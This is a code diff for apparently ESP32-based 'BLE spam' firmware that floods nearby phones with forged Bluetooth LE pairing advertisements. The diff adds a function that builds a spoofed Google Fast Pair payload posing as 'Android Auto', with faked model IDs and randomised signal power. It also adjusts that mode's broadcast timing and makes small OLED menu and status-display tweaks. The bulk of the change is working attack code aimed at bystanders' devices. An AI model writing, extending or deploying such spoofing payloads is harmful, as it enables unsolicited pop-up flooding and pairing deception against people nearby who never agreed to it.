@@ -739,6 +739,7 @@ static uint32_t s_pp_pos;
 static uint32_t s_apple_mix;
 static uint32_t s_fp_pos;
 static uint32_t s_ss_pos;
+static uint32_t s_auto_pos;
 
 static const struct ble_gap_adv_params s_adv_params = {
     .conn_mode = BLE_GAP_CONN_MODE_UND,
@@ -949,6 +950,28 @@ static int build_fastpair_payload(ble_spam_mode_t mode, uint8_t *out, char *name
     return build_fastpair_list(s_android_models, ANDROID_COUNT, out, name, name_len);
 }
 
+static int build_android_auto_payload(uint8_t *out, char *name, size_t name_len)
+{
+    const bool second = (esp_random() & 1) != 0;
+    const uint32_t model = second ? 0x070000 : 0x000007;
+    out[0] = 3;
+    out[1] = 0x03;
+    out[2] = 0x2c;
+    out[3] = 0xfe;
+    out[4] = 6;
+    out[5] = 0x16;
+    out[6] = 0x2c;
+    out[7] = 0xfe;
+    out[8] = (uint8_t)((model >> 16) & 0xff);
+    out[9] = (uint8_t)((model >> 8) & 0xff);
+    out[10] = (uint8_t)(model & 0xff);
+    out[11] = 2;
+    out[12] = 0x0a;
+    out[13] = (uint8_t)((int)(esp_random() % 121) - 100);
+    snprintf(name, name_len, "%s", second ? "Android Auto 2" : "Android Auto");
+    return 14;
+}
+
 static int build_samsung_easysetup(uint8_t *out, char *name, size_t name_len, uint32_t pos)
 {
     static const uint8_t watch_models[] = {
@@ -1007,6 +1030,9 @@ static int build_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t 
             return build_samsung_easysetup(out, name, name_len, s_ss_pos++);
         }
         return build_fastpair_payload(BLE_MODE_ANDROID, out, name, name_len);
+    }
+    if (mode == BLE_MODE_AUTO) {
+        return build_android_auto_payload(out, name, name_len);
     }
     if (mode == BLE_MODE_GOOGLE) {
         return build_fastpair_list(s_google_models, GOOGLE_COUNT, out, name, name_len);
@@ -1126,7 +1152,7 @@ static void spam_task(void *arg)
         } else if (s_mode == BLE_MODE_ANDROID || s_mode == BLE_MODE_ANDROID_ALL || s_mode == BLE_MODE_GOOGLE || s_mode == BLE_MODE_XIAOMI) {
             dwell_ms = 100;
         } else if (s_mode == BLE_MODE_AUTO) {
-            dwell_ms = 120;
+            dwell_ms = 400;
         } else if (s_mode == BLE_MODE_FUSED) {
             dwell_ms = 75;
         }
@@ -1205,14 +1231,15 @@ static void draw_menu(void)
         }
     }
 
+    int start_y = 13 + ((BLE_MENU_ITEMS < visible) ? ((visible - BLE_MENU_ITEMS) * 8) / 2 : 0);
     for (int r = 0; r < visible; r++) {
         int idx = s_menu_top + r;
         if (idx >= BLE_MENU_ITEMS) {
             break;
         }
-        int y = 13 + r * 8;
+        int y = start_y + r * 8;
         if (idx == s_menu_sel) {
-            ssd1306_fill_rect(0, y - 1, OLED_WIDTH, 9, true);
+            ui_fill_round_rect(0, y - 1, OLED_WIDTH, 9);
             ssd1306_draw_text(4, y, s_menu_labels[idx], false);
         } else {
             ssd1306_draw_text(4, y, s_menu_labels[idx], true);
@@ -1471,7 +1498,11 @@ static void draw_status(void)
 
     if (s_paused) {
         if ((s_phase % 2) == 0) {
-            ui_center(43, "PAUSED");
+            const char *txt = "PAUSED";
+            int w = ssd1306_text_width(txt) + 12;
+            int x = (OLED_WIDTH - w) / 2;
+            ui_fill_round_rect(x, 41, w, 10);
+            ssd1306_draw_text(x + 6, 43, txt, false);
         }
     } else {
         ui_center(43, "Spamming");
@@ -1499,6 +1530,7 @@ static void start_spam(ble_spam_mode_t mode, bool targeted, const ble_addr_t *ta
     s_apple_mix = 0;
     s_fp_pos = 0;
     s_ss_pos = 0;
+    s_auto_pos = 0;
     s_view = BLE_VIEW_SPAM;
 
     draw_status();
